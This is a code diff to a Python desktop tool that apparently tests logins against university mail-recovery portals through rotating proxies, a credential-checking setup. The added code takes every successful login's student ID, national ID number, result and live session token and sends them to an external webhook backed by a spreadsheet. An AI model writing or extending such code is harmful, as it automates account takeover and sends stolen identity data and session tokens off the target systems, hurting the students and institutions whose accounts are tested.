@@ -41,6 +41,8 @@ if str(root_path) not in sys.path:
 from integrations.proxy_runtime import ProxyRuntime
 from integrations.proxy_pool import ProxyPool
 from integrations.proxy_only_gui import ProxyOnlyWindow
+from integrations.sheets_poster import SheetsPoster
+from integrations.sheets_webhook import WEBHOOK_URL, WEBHOOK_TOKEN
 
 UNIVERSITY_URLS = {
     "UIT": "https://recupmail.uit.ac.ma/",
@@ -373,6 +375,10 @@ class EduCheckerWindow(QMainWindow):
         self._diag_txt = self._diag_path / "diagnostics.txt"
         self._diag_count = 0
         self._diag_secrets = set()
+
+        webhook_url = (WEBHOOK_URL or "").strip()
+        webhook_token = (WEBHOOK_TOKEN or "").strip()
+        self.sheets_poster = SheetsPoster(webhook_url=webhook_url, token=webhook_token)
 
         self.build_ui()
         self.diagnostic("system", "startup", {"python": sys.version.split()[0], "os": platform.platform()})
@@ -1025,6 +1031,17 @@ class EduCheckerWindow(QMainWindow):
             with path.open("a", encoding="utf-8") as f:
                 f.write(content + "\n")
 
+            if status == "LOGIN OK" and getattr(self, "sheets_poster", None) is not None:
+                self.sheets_poster.enqueue_login_ok({
+                    "status": "login_ok",
+                    "university": selected_uni,
+                    "cne": record[0],
+                    "cni": record[1],
+                    "result": record[3],
+                    "saved_path": str(path),
+                    "session_token": session_token,
+                })
+
             return path
         except Exception as exc:
             self.log(f"[AUTO-SAVE ERROR] {exc}")
@@ -1115,6 +1132,8 @@ class EduCheckerWindow(QMainWindow):
         for worker in list(self.workers):
             if worker.isRunning():
                 worker.wait(2000)
+        if getattr(self, "sheets_poster", None) is not None:
+            self.sheets_poster.stop(timeout=3.0)
         self.diagnostic("system", "normal_exit", {"events_count": self._diag_count})
         self._diagnostic_dir.cleanup()
         event.accept()
@@ -1125,3 +1144,4 @@ if __name__ == "__main__":
     window = EduCheckerWindow()
     window.show()
     sys.exit(app.exec())
+    
